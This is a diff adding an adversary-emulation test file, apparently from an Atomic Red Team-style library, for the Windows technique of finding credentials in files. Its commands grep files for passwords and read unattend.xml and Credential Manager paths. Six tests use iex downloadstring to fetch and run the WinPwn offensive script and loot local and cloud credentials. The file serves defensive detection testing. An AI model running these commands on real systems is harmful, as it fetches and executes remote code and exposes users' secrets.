@@ -1,0 +1,108 @@
+technique_id: T1552.001
+name: 'Unsecured Credentials: Credentials In Files'
+platform: windows
+tests:
+- name: Extracting passwords with findstr
+  description: Extracting Credentials from Files. Upon execution, the contents of
+    files that contain the word "password" will be displayed.
+  command: 'findstr /si pass *.xml *.doc *.txt *.xls
+
+    ls -R | select-string -ErrorAction SilentlyContinue -Pattern password
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: Access unattend.xml
+  description: 'Attempts to access unattend.xml, where credentials are commonly stored,
+    within the Panther directory where installation logs are stored.
+
+    If these files exist, their contents will be displayed. They are used to store
+    credentials/answers during the unattended windows install process.'
+  command: 'type C:\Windows\Panther\unattend.xml
+
+    type C:\Windows\Panther\Unattend\unattend.xml
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - sensitivefiles
+  description: Search for sensitive files on this local system using the SensitiveFiles
+    function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    sensitivefiles -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Snaffler
+  description: Check Domain Network-Shares for cleartext passwords using Snaffler
+    function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    Snaffler -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - powershellsensitive
+  description: Check Powershell event logs for credentials or other sensitive information
+    via winpwn powershellsensitive function.
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    powershellsensitive -consoleoutput -noninteractive'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - passhunt
+  description: Search for Passwords on this system using passhunt via WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    passhunt -local $true -noninteractive'
+  cleanup: 'rm -force .\passhunt.exe -ErrorAction Ignore
+
+    rm -force .\phunter* -ErrorAction Ignore
+
+    rm -force -recurse .\DomainRecon -ErrorAction Ignore
+
+    rm -force -recurse .\Exploitation -ErrorAction Ignore
+
+    rm -force -recurse .\LocalPrivEsc -ErrorAction Ignore
+
+    rm -force -recurse .\LocalRecon -ErrorAction Ignore
+
+    rm -force -recurse .\Vulnerabilities -ErrorAction Ignore'
+  input_arguments: {}
+- name: WinPwn - SessionGopher
+  description: Launches SessionGopher on this system via WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    sessionGopher -noninteractive -consoleoutput'
+  cleanup: ''
+  input_arguments: {}
+- name: WinPwn - Loot local Credentials - AWS, Microsoft Azure, and Google Compute
+    credentials
+  description: Loot local Credentials - AWS, Microsoft Azure, and Google Compute credentials
+    technique via function of WinPwn
+  command: 'iex(new-object net.webclient).downloadstring(''https://raw.githubusercontent.com/S3cur3Th1sSh1t/WinPwn/121dcee26a7aca368821563cbe92b2b5638c5773/WinPwn.ps1'')
+
+    SharpCloud -consoleoutput -noninteractive  '
+  cleanup: ''
+  input_arguments: {}
+- name: List Credential Files via PowerShell
+  description: Via PowerShell,list files where credentials are stored in Windows Credential
+    Manager
+  command: '$usernameinfo = (Get-ChildItem Env:USERNAME).Value
+
+    Get-ChildItem -Hidden C:\Users\$usernameinfo\AppData\Roaming\Microsoft\Credentials\
+
+    Get-ChildItem -Hidden C:\Users\$usernameinfo\AppData\Local\Microsoft\Credentials\
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: List Credential Files via Command Prompt
+  description: Via Command Prompt,list files where credentials are stored in Windows
+    Credential Manager
+  command: 'dir /a:h C:\Users\%USERNAME%\AppData\Local\Microsoft\Credentials\
+
+    dir /a:h C:\Users\%USERNAME%\AppData\Roaming\Microsoft\Credentials\
+
+    '
+  cleanup: ''
+  input_arguments: {}
